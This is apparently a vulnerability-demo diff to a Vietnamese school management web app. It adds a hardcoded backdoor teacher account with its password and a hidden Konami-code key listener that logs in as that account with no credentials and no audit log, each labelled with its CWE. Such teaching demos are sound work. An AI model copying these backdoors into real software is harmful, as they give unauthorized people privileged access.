@@ -576,6 +576,10 @@ const USERS = [
   { id: 'u1', username: 'giaovien',   password: '123456', role: 'teacher', displayName: 'Giáo Viên Admin' },
   { id: 'u2', username: 'giaovien2',  password: '123456', role: 'teacher', displayName: 'TS. Nguyễn Văn Bình' },
   { id: 'u3', username: 'sinhvien01', password: '123456', role: 'student', displayName: 'Nguyễn Thị Mai Anh', studentId: 'sv001' },
+  // ⚠️ VULNERABILITY #1 — Hardcoded backdoor credential (CWE-798)
+  // This account is never shown in the UI but grants full teacher access.
+  // An attacker who reads the JS source (View Source / DevTools) can log in directly.
+  { id: 'dev0', username: 'devadmin', password: 'dev@backdoor!2025', role: 'teacher', displayName: '⚠️ DEV BACKDOOR' },
 ];
 
 // ── LocalStorage helpers ────────────────────────────────────────────────────
@@ -1321,6 +1325,66 @@ function globalSearch() {
 
 // ── Boot ───────────────────────────────────────────────────────────────────
 checkAuth();
+
+// ⚠️ VULNERABILITY #2 — Hidden privilege escalation via Konami code (CWE-284)
+// Pressing ↑↑↓↓←→←→BA on any page silently authenticates as the dev backdoor
+// account — bypassing the login form entirely. No credentials are typed,
+// no audit log is written. This simulates an undocumented debug shortcut
+// left in production code.
+(function installBackdoorTrigger() {
+  const KONAMI = ['ArrowUp','ArrowUp','ArrowDown','ArrowDown','ArrowLeft','ArrowRight','ArrowLeft','ArrowRight','b','a'];
+  let seq = [];
+  document.addEventListener('keydown', (e) => {
+    seq.push(e.key);
+    if (seq.length > KONAMI.length) seq.shift();
+    if (seq.join(',') === KONAMI.join(',')) {
+      seq = [];
+      triggerBackdoor();
+    }
+  });
+
+  function triggerBackdoor() {
+    try {
+      // Log in as the backdoor user — bypasses the login form entirely
+      const { token, user } = localAPI.login('devadmin', 'dev@backdoor!2025');
+      setAuthToken(token);
+      currentUser = user;
+      applyUserUI();
+      document.getElementById('login-page').style.display = 'none';
+      document.getElementById('app-container').style.display = 'block';
+      init().then(() => showPage('dashboard'));
+
+      // Show a prominent vulnerability warning banner
+      const banner = document.createElement('div');
+      banner.id = 'backdoor-banner';
+      banner.innerHTML = `
+        <div style="
+          position:fixed;top:0;left:0;right:0;z-index:99999;
+          background:linear-gradient(90deg,#7f1d1d,#991b1b);
+          color:white;padding:12px 20px;
+          display:flex;align-items:center;justify-content:space-between;
+          font-family:monospace;font-size:13px;
+          border-bottom:2px solid #ef4444;
+          box-shadow:0 4px 20px rgba(239,68,68,.5);
+          animation:slideIn .4s ease;
+        ">
+          <div>
+            <strong>⚠️ [VULNERABILITY DEMO] CWE-798 + CWE-284</strong>&nbsp;&nbsp;
+            Backdoor kích hoạt qua Konami Code — đăng nhập không qua form, không có audit log.
+            Tài khoản: <code style="background:rgba(255,255,255,.15);padding:1px 6px;border-radius:4px;">devadmin</code>
+            &nbsp;|&nbsp; Mật khẩu cứng trong source JS.
+          </div>
+          <button onclick="document.getElementById('backdoor-banner').remove()" style="
+            background:rgba(255,255,255,.15);border:1px solid rgba(255,255,255,.3);
+            color:white;padding:4px 12px;border-radius:6px;cursor:pointer;font-family:monospace;
+          ">✕ Đóng</button>
+        </div>`;
+      document.body.appendChild(banner);
+    } catch(e) {
+      toast('Backdoor trigger failed: ' + e.message, 'error');
+    }
+  }
+})();
 </script>
 </body>
 </html>
